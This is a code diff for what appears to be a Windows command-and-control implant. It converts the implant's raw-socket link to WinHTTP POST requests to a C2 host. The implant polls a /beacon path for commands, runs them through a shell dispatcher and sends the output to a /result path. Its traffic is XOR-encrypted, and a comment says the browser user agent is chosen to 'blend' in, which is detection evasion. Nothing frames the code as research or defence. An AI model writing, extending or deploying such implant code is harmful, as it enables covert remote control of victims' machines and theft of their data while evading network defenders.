@@ -1,8 +1,7 @@
 #define WIN32_LEAN_AND_MEAN
 
-#include <winsock2.h>
-#include <ws2tcpip.h>
 #include <windows.h>
+#include <winhttp.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
@@ -17,7 +16,7 @@
 #include "modules/whiterose/whiterose.h"
 
 #ifdef _MSC_VER
-#pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "winhttp.lib")
 #endif
 
 /*
@@ -56,7 +55,7 @@ enum {
     FS_LOADER_PATH_MAX = MAX_PATH + 64,
     FS_CONFIG_PATH_MAX = FS_LOADER_PATH_MAX * 2,
     FS_MESSAGE_MAX = 512,
-    FS_C2_PORT_DEFAULT = 4444,
+    FS_C2_PORT_DEFAULT = 8080,
     FS_PORT_MAX = 65535,
     FS_BEACON_EXTRA = 8,
     FS_SHELLEXEC_MIN_SUCCESS = 32,
@@ -104,6 +103,7 @@ typedef struct fs_agent_ctx_s {
     char agent_id[FS_AGENT_ID_MAX];
     char traffic_key[FS_TRAFFIC_KEY_MAX];
     size_t traffic_key_len;
+    HINTERNET http_session;
 } fs_agent_ctx_s;
 
 typedef struct fs_service_state_s {
@@ -306,78 +306,92 @@ static bool fs_agent_init(fs_agent_ctx_s *ctx) {
     return true;
 }
 
-static SOCKET fs_agent_connect(const fs_agent_ctx_s *ctx) {
-    if (ctx == NULL || ctx->c2_port <= 0 || ctx->c2_port > FS_PORT_MAX) {
-        return INVALID_SOCKET;
-    }
+/** WinHTTP user agent: a neutral browser string blends better than the tool name. */
+#define FS_HTTP_USER_AGENT L"Mozilla/5.0"
 
-    struct sockaddr_in server = {0};
-    server.sin_family = AF_INET;
-    server.sin_addr.s_addr = inet_addr(ctx->c2_addr);
-    server.sin_port = htons((u_short)ctx->c2_port);
-
-    SOCKET socket_handle = socket(AF_INET, SOCK_STREAM, 0);
-    if (socket_handle == INVALID_SOCKET) {
-        return INVALID_SOCKET;
-    }
-
-    if (connect(socket_handle, (const struct sockaddr *)&server,
-                             (int)sizeof(server)) ==
-        SOCKET_ERROR) {
-        closesocket(socket_handle);
-        return INVALID_SOCKET;
-    }
-
-    return socket_handle;
+/* Open the WinHTTP session used for all C2 requests. */
+static bool fs_http_open(fs_agent_ctx_s *ctx) {
+    ctx->http_session = WinHttpOpen(FS_HTTP_USER_AGENT, WINHTTP_ACCESS_TYPE_NO_PROXY,
+                                    WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    return ctx->http_session != NULL;
 }
 
-static bool fs_send_all(SOCKET socket_handle, const char *data, size_t length) {
-    if (socket_handle == INVALID_SOCKET || data == NULL) {
+/* Read the full WinHTTP response body into resp. */
+static size_t fs_http_read_body(HINTERNET request, char *resp, size_t resp_cap) {
+    size_t used = 0U;
+    DWORD available = 0U;
+    while (WinHttpQueryDataAvailable(request, &available) && available > 0U) {
+        if (used + (size_t)available + 1U > resp_cap) {
+            break;
+        }
+        DWORD read = 0U;
+        if (!WinHttpReadData(request, resp + used, available, &read) || read == 0U) {
+            break;
+        }
+        used += (size_t)read;
+    }
+    return used;
+}
+
+/* Send one HTTP POST request with an XOR-encrypted body and read the reply. */
+static bool fs_http_post(fs_agent_ctx_s *ctx, const wchar_t *path,
+                         const char *body, size_t body_len,
+                         char *resp, size_t resp_cap, size_t *resp_len) {
+    wchar_t host_w[FS_C2_ADDR_MAX] = {0};
+    (void)MultiByteToWideChar(CP_UTF8, 0, ctx->c2_addr, -1, host_w, FS_C2_ADDR_MAX);
+
+    HINTERNET connect = WinHttpConnect(ctx->http_session, host_w,
+                                       (INTERNET_PORT)ctx->c2_port, 0);
+    if (connect == NULL) {
         return false;
     }
 
-    size_t sent = 0U;
-    while (sent < length) {
-        const size_t remaining = length - sent;
-        const int chunk = remaining > (size_t)INT_MAX ? INT_MAX : (int)remaining;
-        const int result = send(socket_handle, data + sent, chunk, 0);
-        if (result == SOCKET_ERROR || result == 0) {
+    HINTERNET request = WinHttpOpenRequest(connect, L"POST", path, NULL,
+                                           WINHTTP_NO_REFERER,
+                                           WINHTTP_DEFAULT_ACCEPT_TYPES, 0);
+    if (request == NULL) {
+        WinHttpCloseHandle(connect);
+        return false;
+    }
+
+    char enc[FS_OUTPUT_MAX] = {0};
+    if (body_len > 0U) {
+        if (body_len >= sizeof(enc)) {
+            WinHttpCloseHandle(request);
+            WinHttpCloseHandle(connect);
             return false;
         }
-        sent += (size_t)result;
+        memcpy(enc, body, body_len);
+        if (ctx->traffic_key_len > 0U) {
+            (void)xor_transform((const uint8_t *)enc, (uint8_t *)enc, body_len,
+                                (const uint8_t *)ctx->traffic_key, ctx->traffic_key_len);
+        }
     }
 
-    return true;
-}
-
-static bool fs_recv_line(fs_agent_ctx_s *ctx, SOCKET socket_handle, char *buffer,
-                         size_t buffer_len) {
-    if (socket_handle == INVALID_SOCKET || buffer == NULL || buffer_len < 2U) {
+    const DWORD enc_len = (DWORD)body_len;
+    const LPVOID body_ptr = body_len > 0U ? (LPVOID)enc : NULL;
+    if (!WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                            body_ptr, enc_len, enc_len, 0) ||
+        !WinHttpReceiveResponse(request, NULL)) {
+        WinHttpCloseHandle(request);
+        WinHttpCloseHandle(connect);
         return false;
     }
 
-    const int received = recv(socket_handle, buffer, (int)(buffer_len - 1U), 0);
-    if (received <= 0) {
-        return false;
-    }
+    const size_t used = fs_http_read_body(request, resp, resp_cap);
 
-    if (ctx != NULL && ctx->traffic_key_len > 0U) {
-        (void)xor_transform((const uint8_t *)buffer, (uint8_t *)buffer,
-                            (size_t)received, (const uint8_t *)ctx->traffic_key,
-                            ctx->traffic_key_len);
-    }
-    buffer[received] = '\0';
-    return true;
-}
+    WinHttpCloseHandle(request);
+    WinHttpCloseHandle(connect);
 
-/* Send one message, XOR-encrypting it with the shared key when configured. */
-static bool fs_send_wire(fs_agent_ctx_s *ctx, SOCKET socket_handle, char *data,
-                         size_t length) {
-    if (ctx->traffic_key_len > 0U && length > 0U) {
-        (void)xor_transform((const uint8_t *)data, (uint8_t *)data, length,
+    if (ctx->traffic_key_len > 0U && used > 0U) {
+        (void)xor_transform((const uint8_t *)resp, (uint8_t *)resp, used,
                             (const uint8_t *)ctx->traffic_key, ctx->traffic_key_len);
     }
-    return fs_send_all(socket_handle, data, length);
+    resp[used] = '\0';
+    if (resp_len != NULL) {
+        *resp_len = used;
+    }
+    return true;
 }
 
 /*
@@ -481,20 +495,14 @@ static void fs_dispatch_command(fs_agent_ctx_s *ctx, const char *command, char *
     fs_cmd_shell(ctx, command, output, output_len);
 }
 
-static bool fs_agent_session(fs_agent_ctx_s *ctx, SOCKET socket_handle) {
+static bool fs_agent_session(fs_agent_ctx_s *ctx) {
     char command[FS_COMMAND_MAX] = {0};
     char output[FS_OUTPUT_MAX] = {0};
     char result[FS_OUTPUT_MAX + FS_RESULT_EXTRA] = {0};
 
     for (;;) {
-        char beacon[FS_AGENT_ID_MAX + FS_BEACON_EXTRA] = {0};
-        const int beacon_len = snprintf(beacon, sizeof(beacon), "BEACON %s", ctx->agent_id);
-        if (beacon_len < 0 || (size_t)beacon_len >= sizeof(beacon) ||
-            !fs_send_wire(ctx, socket_handle, beacon, (size_t)beacon_len)) {
-            return false;
-        }
-
-        if (!fs_recv_line(ctx, socket_handle, command, sizeof(command))) {
+        if (!fs_http_post(ctx, L"/beacon", ctx->agent_id, strlen(ctx->agent_id),
+                          command, sizeof(command), NULL)) {
             return false;
         }
 
@@ -503,7 +511,7 @@ static bool fs_agent_session(fs_agent_ctx_s *ctx, SOCKET socket_handle) {
             continue;
         }
 
-        /* Server-requested reconnect: close cleanly and re-register with BEACON. */
+        /* Server-requested reconnect: back off and poll again. */
         if (strcmp(command, FS_RECONNECT_CMD) == 0) {
             return false;
         }
@@ -513,11 +521,14 @@ static bool fs_agent_session(fs_agent_ctx_s *ctx, SOCKET socket_handle) {
 
         memset(result, 0, sizeof(result));
         const int result_len =
-            snprintf(result, sizeof(result), "RESULT %s %s", ctx->agent_id, output);
-        if (result_len < 0 || (size_t)result_len >= sizeof(result) ||
-            !fs_send_wire(ctx, socket_handle, result, (size_t)result_len)) {
+            snprintf(result, sizeof(result), "%s %s", ctx->agent_id, output);
+        if (result_len < 0 || (size_t)result_len >= sizeof(result)) {
             return false;
         }
+
+        /* Reuse the command buffer for the ack; it is repopulated next beacon. */
+        (void)fs_http_post(ctx, L"/result", result, (size_t)result_len,
+                           command, sizeof(command), NULL);
 
         Sleep((DWORD)FS_BEACON_INTERVAL_MS);
     }
@@ -530,9 +541,7 @@ static DWORD WINAPI fs_agent_run(LPVOID parameter) {
     if (!fs_agent_init(&ctx)) {
         return 1U;
     }
-
-    WSADATA wsa = {0};
-    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) {
+    if (!fs_http_open(&ctx)) {
         return 1U;
     }
 
@@ -542,15 +551,9 @@ static DWORD WINAPI fs_agent_run(LPVOID parameter) {
             continue;
         }
 
-        SOCKET socket_handle = fs_agent_connect(&ctx);
-        if (socket_handle == INVALID_SOCKET) {
+        if (!fs_agent_session(&ctx)) {
             Sleep((DWORD)FS_RECONNECT_DELAY_MS);
-            continue;
         }
-
-        (void)fs_agent_session(&ctx, socket_handle);
-        closesocket(socket_handle);
-        Sleep((DWORD)FS_RECONNECT_DELAY_MS);
     }
 }
 
